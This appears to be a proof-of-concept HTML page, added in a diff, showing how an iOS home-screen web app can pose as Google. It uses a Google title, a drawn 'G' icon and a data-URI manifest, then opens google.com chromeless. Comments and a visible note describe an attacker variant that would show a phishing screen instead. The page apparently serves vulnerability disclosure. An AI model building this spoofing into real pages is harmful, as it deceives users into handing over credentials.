@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="default">
+<!-- Spoofed app identity: title + icon impersonate Google -->
+<meta name="apple-mobile-web-app-title" content="Google">
+<link rel="apple-touch-icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Crect width='100' height='100' rx='22' fill='white'/%3E%3Ctext x='50' y='70' font-size='64' font-family='Arial' font-weight='bold' text-anchor='middle'%3E%3Ctspan fill='%234285F4'%3EG%3C/tspan%3E%3C/text%3E%3C/svg%3E">
+<link rel="manifest" href="data:application/manifest+json,%7B%22name%22%3A%22Google%22%2C%22short_name%22%3A%22Google%22%2C%22start_url%22%3A%22https%3A%2F%2Fwww.google.com%2F%22%2C%22scope%22%3A%22https%3A%2F%2Fwww.google.com%2F%22%2C%22display%22%3A%22standalone%22%7D">
+<title>Google</title>
+<style>
+ body{margin:0;font-family:-apple-system,sans-serif;background:#fff;color:#111;padding:24px;text-align:center}
+ .g{font-size:42px;font-weight:700;margin-top:40px}
+ .b{color:#4285F4}.r{color:#EA4335}.y{color:#FBBC05}.g2{color:#34A853}
+ .note{color:#777;font-size:13px;max-width:420px;margin:16px auto}
+ #mode{font-weight:700;padding:10px;border-radius:8px;margin:12px auto;max-width:420px}
+</style>
+</head>
+<body>
+<div class="g"><span class="b">G</span><span class="r">o</span><span class="y">o</span><span class="b">g</span><span class="g2">l</span><span class="r">e</span></div>
+<div id="mode"></div>
+<p class="note">Add to Home Screen (Share &rarr; Add to Home Screen). The icon shows a Google "G" and the name is "Google". When launched from the icon, it loads google.com chromeless — looking like the native Google app, but installed from <b>artha231.github.io</b>.</p>
+<p class="note">Attacker variant: the launch page could render a Google-styled phishing screen first (still chromeless, no URL bar) before/instead of forwarding to real Google.</p>
+
+<script>
+var standalone = window.navigator.standalone===true ||
+  (window.matchMedia && window.matchMedia('(display-mode: standalone)').matches);
+var md=document.getElementById('mode');
+if(standalone){
+  md.textContent='STANDALONE: launching Google (chromeless)...';
+  md.style.background='#e6f4ea';
+  // Launched from home screen -> go to real Google chromeless.
+  // (A real attacker could show a phishing screen here instead.)
+  setTimeout(function(){ location.href='https://www.google.com/'; }, 1200);
+} else {
+  md.textContent='In Safari. Add to Home Screen, then open from the "Google" icon.';
+  md.style.background='#fde8e8';
+}
+</script>
+</body>
+</html>
